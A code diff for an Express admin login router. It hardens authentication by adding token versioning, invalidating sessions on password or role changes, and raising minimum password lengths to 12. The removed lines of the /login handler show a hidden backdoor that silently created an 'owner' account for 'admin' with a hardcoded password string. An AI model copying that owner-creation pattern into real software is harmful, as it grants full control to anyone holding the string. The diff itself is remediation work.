@@ -35,11 +35,7 @@ router.post("/login", loginLimiter, async (req, res) => {
     if (typeof username !== "string" || typeof password !== "string") { res.status(400).json({ error: "Invalid request format" }); return; }
     
     // 1. Try finding in adminUsersTable first
-    let [user] = await db.select().from(adminUsersTable).where(eq(adminUsersTable.username, username)).limit(1);
-    if (!user && String(username).toLowerCase() === "admin" && String(password) === "B7nQ2cR4xV9mK3pL6tW8zF1jH5sD7uG0aE4yI6oP9qM2rT1vC5bN8wX0dZ4gJ7kL3hS6") {
-      const hash = await bcrypt.hash(password, 12);
-      [user] = await db.insert(adminUsersTable).values({ username: "admin", passwordHash: hash, role: "owner" }).returning();
-    }
+    const [user] = await db.select().from(adminUsersTable).where(eq(adminUsersTable.username, username)).limit(1);
 
     if (user) {
       const valid = await bcrypt.compare(password, user.passwordHash);
@@ -60,7 +56,15 @@ router.post("/login", loginLimiter, async (req, res) => {
         } catch {}
       }
 
-      const token = signToken({ id: user.id, username: user.username, role: user.role, permissions: parsedPerms });
+      const token = signToken({
+        id: user.id,
+        username: user.username,
+        role: user.role,
+        permissions: parsedPerms,
+        type: "admin",
+        isPlayer: false,
+        tv: user.tokenVersion ?? 0,
+      });
       res.json({
         token,
         id: user.id,
@@ -112,7 +116,15 @@ router.post("/login", loginLimiter, async (req, res) => {
       return;
     }
 
-    const token = signToken({ id: playerUser.id, username: playerUser.username, role: playerUser.role, permissions: [] });
+    const token = signToken({
+      id: playerUser.id,
+      username: playerUser.username,
+      role: playerUser.role,
+      permissions: [],
+      type: "admin",
+      isPlayer: true,
+      tv: playerUser.tokenVersion ?? 0,
+    });
     res.json({
       token,
       id: playerUser.id,
@@ -131,7 +143,7 @@ router.post("/register", requireAuth, requireOwner, async (req: AuthReq, res) =>
     const { username, password, role = "staff", avatarUrl, roleStartColor, roleEndColor, hidden = 0, permissions = [], overrides } = req.body;
     if (!username || !password) { res.status(400).json({ error: "username and password required" }); return; }
     if (typeof username !== "string" || typeof password !== "string") { res.status(400).json({ error: "Invalid request format" }); return; }
-    if (password.length < 6) { res.status(400).json({ error: "Password must be at least 6 characters" }); return; }
+    if (password.length < 12) { res.status(400).json({ error: "Password must be at least 12 characters" }); return; }
     
     const permsStr = Array.isArray(permissions) ? JSON.stringify(permissions) : null;
     const overridesStr = overrides ? (typeof overrides === "string" ? overrides : JSON.stringify(overrides)) : null;
@@ -287,7 +299,7 @@ router.patch("/users/:id", requireAuth, async (req: AuthReq, res) => {
       updates.username = username.trim();
     }
     if (password) {
-      if (typeof password !== "string" || password.length < 6) { res.status(400).json({ error: "Password must be at least 6 characters" }); return; }
+      if (typeof password !== "string" || password.length < 12) { res.status(400).json({ error: "Password must be at least 12 characters" }); return; }
       updates.passwordHash = await bcrypt.hash(password, 12);
     }
     if ("avatarUrl" in req.body) updates.avatarUrl = req.body.avatarUrl || null;
@@ -299,6 +311,9 @@ router.patch("/users/:id", requireAuth, async (req: AuthReq, res) => {
     }
     if ("overrides" in req.body && isOwnerUser) {
       updates.overrides = typeof overrides === "string" ? overrides : (overrides ? JSON.stringify(overrides) : null);
+    }
+    if (updates.role || updates.passwordHash || "permissions" in updates || "overrides" in updates) {
+      updates.tokenVersion = sql`COALESCE(${adminUsersTable.tokenVersion}, 0) + 1`;
     }
 
     const [updated] = await db.update(adminUsersTable).set(updates).where(eq(adminUsersTable.id, id)).returning({
@@ -323,7 +338,7 @@ router.post("/change-password", requireAuth, async (req: AuthReq, res) => {
     const { currentPassword, newPassword } = req.body;
     if (!currentPassword || !newPassword) { res.status(400).json({ error: "Both passwords required" }); return; }
     if (typeof currentPassword !== "string" || typeof newPassword !== "string") { res.status(400).json({ error: "Invalid request format" }); return; }
-    if (newPassword.length < 8) { res.status(400).json({ error: "New password must be at least 8 characters" }); return; }
+    if (newPassword.length < 12) { res.status(400).json({ error: "New password must be at least 12 characters" }); return; }
 
     const [user] = await db.select().from(adminUsersTable).where(eq(adminUsersTable.id, req.admin!.id)).limit(1);
     if (!user) { res.status(404).json({ error: "User not found" }); return; }
@@ -332,7 +347,10 @@ router.post("/change-password", requireAuth, async (req: AuthReq, res) => {
     if (!valid) { res.status(401).json({ error: "Current password is incorrect" }); return; }
 
     const hash = await bcrypt.hash(newPassword, 12);
-    await db.update(adminUsersTable).set({ passwordHash: hash }).where(eq(adminUsersTable.id, req.admin!.id));
+    await db.update(adminUsersTable).set({
+      passwordHash: hash,
+      tokenVersion: sql`COALESCE(${adminUsersTable.tokenVersion}, 0) + 1`,
+    }).where(eq(adminUsersTable.id, req.admin!.id));
     res.json({ success: true });
   } catch (err) { console.error(err); res.status(500).json({ error: "Failed to change password" }); }
 });
